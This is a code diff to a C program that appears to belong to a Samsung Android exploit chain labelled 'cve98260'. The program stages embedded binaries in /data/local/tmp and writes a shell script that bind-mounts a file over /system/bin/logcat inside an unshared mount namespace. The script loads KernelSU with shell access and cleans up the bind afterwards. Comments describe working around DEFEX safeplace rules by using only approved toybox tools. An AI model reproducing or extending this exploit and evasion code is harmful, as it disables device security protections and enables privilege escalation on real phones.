@@ -35,7 +35,6 @@
 #define WORK_DIR "/data/local/tmp/w"
 #define TIMER_PATH WORK_DIR "/libtimer.so"
 #define UHEXEC_PATH WORK_DIR "/uhexec"
-#define NSBIND_PATH WORK_DIR "/nsbind"
 #define ACTION_PATH WORK_DIR "/umh_action.sh"
 #define ACTION_LOG WORK_DIR "/umh-action.log"
 #define UHEXEC_LOG WORK_DIR "/uhexec.log"
@@ -51,8 +50,6 @@ extern const unsigned char cve98260_timer_start[];
 extern const unsigned char cve98260_timer_end[];
 extern const unsigned char cve98260_uhexec_start[];
 extern const unsigned char cve98260_uhexec_end[];
-extern const unsigned char cve98260_nsbind_start[];
-extern const unsigned char cve98260_nsbind_end[];
 
 static void say(const char *fmt, ...)
 {
@@ -150,18 +147,29 @@ static int write_action(const char *pkg)
         "exec >%s 2>&1\n"
         "echo \"start uid=$(id -u) ctx=$(cat /proc/self/attr/current "
         "2>/dev/null) enforce=$(getenforce 2>/dev/null)\"\n"
-        /* Toybox has neither `mount --make-rprivate` nor
-         * `unshare --propagation=private`, so a shell-driven `unshare -m`
-         * inherits init's shared propagation and the bind leaks back out to
-         * every process on the phone. The nsbind helper does the whole
-         * atomic sequence (unshare CLONE_NEWNS, make / rprivate, bind, exec)
-         * in C so the kernel actually sees the private flag before the bind. */
-        "%s %s /system/bin/logcat /system/bin/logcat late-load "
-        "--allow-shell --package-name %s\n"
+        /* The private-propagation inside unshare -m is not reachable from
+         * shell on Samsung (toybox has neither `mount --make-rprivate` nor
+         * `unshare --propagation=private`), and a native helper is killed
+         * by DEFEX safeplace rules before KSU loads. So the bind inside
+         * the child's mount namespace propagates back to init via the
+         * shared peer group. Run the chain as before, then detach the
+         * leftover bind from init's namespace at the end with umount -l
+         * - /system/bin/umount is toybox and safeplace-approved. */
+        "unshare -m sh -c '\n"
+        "  mount --bind %s /system/bin/logcat || { echo mount_failed; "
+        "exit 11; }\n"
+        "  echo \"bind mounted kdp\"\n"
+        "  /system/bin/logcat --version\n"
+        "  /system/bin/logcat late-load --allow-shell --package-name %s\n"
+        "  echo \"late_rc=$?\"\n"
+        "'\n"
         "echo \"outer_rc=$?\"\n"
+        /* Detach whatever propagated into our namespace (init's). Lazy
+         * because other processes may hold the bind open at this instant. */
+        "umount -l /system/bin/logcat 2>/dev/null\n"
         "grep -i kernelsu /proc/modules 2>/dev/null || echo no-module\n"
         "dmesg | tail -n 4000 > %s 2>&1\n",
-        ACTION_LOG, NSBIND_PATH, KSUD_PATH, pkg, DMESG_LOG);
+        ACTION_LOG, KSUD_PATH, pkg, DMESG_LOG);
 
     if (n < 0 || (size_t)n >= sizeof(script)) {
         say("[rmg] action script too long\n");
@@ -343,8 +351,6 @@ static int run_supervisor(void)
                    0755) ||
         stage_blob(UHEXEC_PATH, cve98260_uhexec_start,
                    cve98260_uhexec_end, 0755) ||
-        stage_blob(NSBIND_PATH, cve98260_nsbind_start,
-                   cve98260_nsbind_end, 0755) ||
         write_action(pkg))
         return 1;
 
